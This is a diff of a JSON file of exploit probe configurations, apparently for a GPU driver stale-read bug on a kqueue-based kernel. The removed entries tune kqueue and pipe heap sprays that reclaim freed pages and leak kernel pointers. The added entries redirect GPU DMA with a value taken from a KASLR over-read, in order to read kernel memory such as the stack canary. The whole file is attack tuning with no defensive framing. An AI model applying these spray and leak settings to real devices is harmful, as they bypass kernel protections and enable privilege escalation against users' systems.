@@ -1,43 +1,29 @@
 [
  {
-  "name": "gpu_kq_leak_pre",
+  "name": "gpu_va_patch_user",
   "probe": "gpu_stale_read",
   "spec": {
    "mode": "full",
-   "warmup": true,
-   "pipe_spray": 0,
-   "kq_pre_spray": 60,
-   "kq_spray": 60,
-   "set_nofile": true,
-   "nofile": 1024,
-   "refresh_check": false
+   "va_read": true,
+   "fd_pipe": 5,
+   "fd_gc": 7,
+   "fd_cmd": 8,
+   "patch_val": "0x600000000",
+   "dma_len": 256
   },
-  "note": "pre-fill the 320 bin with 60 kqueues before freeing the victim pages, then 60 more after: the post-free slabs must come from fresh pages. Scan DST for kqueue self-pointers at +0x88/+0xe8"
+  "note": "dataflow validation: runtime-patch the DMA source to the CMD buffer (a mapped user VA). DST must read back the PM4 packet dwords (0xC0055000, 0x8C00C000, ...) instead of the 0xee poison. No kernel address involved"
  },
  {
-  "name": "gpu_kq_leak",
+  "name": "gpu_va_read",
   "probe": "gpu_stale_read",
   "spec": {
    "mode": "full",
-   "warmup": true,
-   "pipe_spray": 0,
-   "kq_spray": 80,
-   "set_nofile": true,
-   "nofile": 1024,
-   "refresh_check": false
+   "va_read": true,
+   "fd_pipe": 5,
+   "fd_gc": 7,
+   "fd_cmd": 8,
+   "patch_off": 368
   },
-  "note": "single-wave 80 kqueue spray (no reclaim observed 2026-12-17)"
- },
- {
-  "name": "gpu_kq_leak_pipe",
-  "probe": "gpu_stale_read",
-  "spec": {
-   "mode": "full",
-   "warmup": true,
-   "pipe_spray": 16,
-   "kq_spray": 0,
-   "refresh_check": false
-  },
-  "note": "positive control: the proven pipe-marker reclaim arm (no kqueue spray)"
+  "note": "DMA source patched at runtime from the KASLR over-read reply (+0x170 = &__stack_chk_guard) through a pipe into PM4[2..3]; if the GPU translates kernel VAs, DST shows the guard value instead of the 0xee poison"
  }
 ]
